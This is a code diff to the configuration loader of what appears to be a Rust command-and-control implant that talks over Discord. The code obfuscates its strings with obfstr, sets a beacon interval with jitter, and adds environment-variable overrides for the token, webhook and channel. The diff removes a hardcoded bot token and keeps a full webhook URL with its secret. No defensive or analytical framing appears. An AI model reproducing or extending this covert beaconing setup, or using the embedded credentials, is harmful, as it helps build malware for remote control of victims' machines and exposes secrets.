@@ -15,13 +15,28 @@ pub struct Config {
 
 impl Config {
     pub fn load() -> Self {
-        Config {
-            discord_bot_token: obfstr::obfstr!("MTUyMDkxNTc0NzkzMTY4OTA0MQ.G7uAMS.rL2vuSiZ4Bb4hOD24E8FpjjBVqFZFUhvLw5X6s").to_string(),
-            discord_guild_id: 1520914737305751803,
-            discord_channel_id: 1520914737305751806,
-            discord_webhook: obfstr::obfstr!(
+        // Token priority: environment variable > hardcoded
+        // Set PC_TOKEN env var to override without recompiling
+        let token = std::env::var("PC_TOKEN").unwrap_or_else(|_| {
+            obfstr::obfstr!("YOUR_NEW_TOKEN_HERE").to_string()
+        });
+
+        let webhook = std::env::var("PC_WEBHOOK").unwrap_or_else(|_| {
+            obfstr::obfstr!(
                 "https://discord.com/api/webhooks/1520918673676697650/5bs7UCeyufQZmlF8RZTLONBBUm26CHUIk6B0tNSbcun_lTIkY36XiksR-DmBYnbWK7T5"
-            ).to_string(),
+            ).to_string()
+        });
+
+        let channel_id: u64 = std::env::var("PC_CHANNEL")
+            .ok()
+            .and_then(|s| s.parse().ok())
+            .unwrap_or(1520914737305751806);
+
+        Config {
+            discord_bot_token: token,
+            discord_guild_id: 1520914737305751803,
+            discord_channel_id: channel_id,
+            discord_webhook: webhook,
             encryption_key: Self::derive_key(),
             beacon_interval_ms: 15_000,
             jitter_percent: 30,
